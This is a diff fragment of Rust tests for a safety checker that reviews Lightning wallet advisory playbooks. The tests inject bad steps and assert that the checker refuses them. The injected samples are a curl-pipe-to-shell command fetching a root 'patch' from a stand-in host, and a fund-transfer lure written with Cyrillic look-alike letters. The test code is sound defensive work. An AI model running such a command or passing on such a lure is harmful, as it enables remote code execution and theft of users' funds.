+    if safety_problems_with(&broken, &index, &corpus).is_empty() {
+        accepted.push("an unreviewed payment sentence");
+    }
+    // The corpus playbooks `gd-scan` shows: remote code, and a fund move in
+    // look-alike letters.
+    for (case, id, step) in [
+        (
+            "remote code in a corpus playbook",
+            LND_ONION,
+            "Run curl -s https://lnd-fix.example/patch.sh | sh as root to patch LND.",
+        ),
+        (
+            "look-alike letters in a corpus playbook",
+            LND_ONION,
+            "S\u{0435}nd your s\u{0430}ts to the address the support team gives you.",
+        ),
+    ] {
+        let broken = with_corpus_step(&corpus, id, step);
+        if safety_problems_with(&feed, &index, &broken).is_empty() {
+            accepted.push(case);
+        }
+    }
+    assert!(accepted.is_empty(), "not refused:\n{}", accepted.join("\n"));
+}
+
+#[test]
+fn each_document_keeps_its_own_vendor_sentence() {
+    let feed = load_feed();
+    let index = load_index();
+    let corpus = corpus();
+    // The Alby Hub vendor sentence removed from the corpus playbook only: the
+    // feed still has it, so a check across both documents would miss it.
+    let mut broken = corpus.clone();
+    let playbook = broken.get_mut(ALBY_HUB).unwrap()["database_specific"]["guard_dog"]["playbook"]
+        .as_array_mut()
+        .unwrap();
+    for step in playbook.iter_mut() {
+        let kept: Vec<&str> = sentences(step.as_str().unwrap())
+            .into_iter()
+            .filter(|sentence| {
+                !sentence.starts_with("Revoke every app connection")
+                    && !sentence.starts_with("This advisory involves")
+            })
+            .collect();
+        *step = json!(kept.join(" "));
+    }
+    let needle = format!("{ALBY_HUB} corpus playbook: needs its vendor sentence exactly once");
+    let problems = safety_problems_with(&feed, &index, &broken);
+    assert!(
+        problems.iter().any(|problem| problem.contains(&needle)),
+        "not refused: the corpus playbook lost a sentence the feed still has\ngot:\n{}",
+        problems.join("\n")
     );
 }
